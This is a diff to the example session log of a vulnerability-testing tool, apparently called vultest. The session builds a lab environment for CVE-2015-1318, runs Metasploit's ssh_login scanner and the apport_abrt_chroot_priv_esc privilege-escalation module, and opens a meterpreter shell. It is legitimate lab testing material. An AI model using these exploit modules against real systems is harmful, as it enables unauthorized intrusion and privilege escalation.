@@ -471,8 +471,8 @@ meterpreter > exit
     `\/__/     \/_____/    \/___/       \/_/    \/___/     \/_____/      \/_/
 
 
-vultest > set TESTDIR /Users/redsloop/local-vulenv
-[*] testdir => /Users/redsloop/local-vulenv
+vultest > set TESTDIR $HOME/LocalVulenv
+[*] testdir => $HOME/LocalVulenv
 vultest > test CVE-2015-1318
 Vulnerability environment list
 +--+-------------+
@@ -481,18 +481,20 @@ Vulnerability environment list
 |1 |CVE-2015-1318|
 +--+-------------+
 Select an id for testing vulnerability envrionment? CVE-2015-1318
-[*] Create vulnerability environment
 Do you select a vagrant image in local? no
 Do you select a vagrant image in Vagrant Cloud? no
-[+] Start up
+[+] Startup
 CVE-2015-1318 > exploit
-[*] Change value of ATTACKHOST
 [*] ATTACKHOST => 192.168.177.177
+[*] Prepare for an attack envionment
+If you start the attack, puress ENTER key
 [*] Exploit attack
 [+] auxiliary/scanner/ssh/ssh_login
 [+] exploit/linux/local/apport_abrt_chroot_priv_esc
+Result: Attack Succeed(See Report)
+
 [*] Brake into target machine
-meterpreter > ipconfig
+meterpreter > ifconfig
 
 Interface  1
 ============
@@ -521,12 +523,12 @@ IPv6 Netmask : ffff:ffff:ffff:ffff::
 Interface  3
 ============
 Name         : eth1
-Hardware MAC : 08:00:27:d4:c0:71
+Hardware MAC : 08:00:27:38:68:cb
 MTU          : 1500
 Flags        : UP,BROADCAST,MULTICAST
 IPv4 Address : 192.168.177.177
 IPv4 Netmask : 255.255.255.0
-IPv6 Address : fe80::a00:27ff:fed4:c071
+IPv6 Address : fe80::a00:27ff:fe38:68cb
 IPv6 Netmask : ffff:ffff:ffff:ffff::
 
 meterpreter > exit
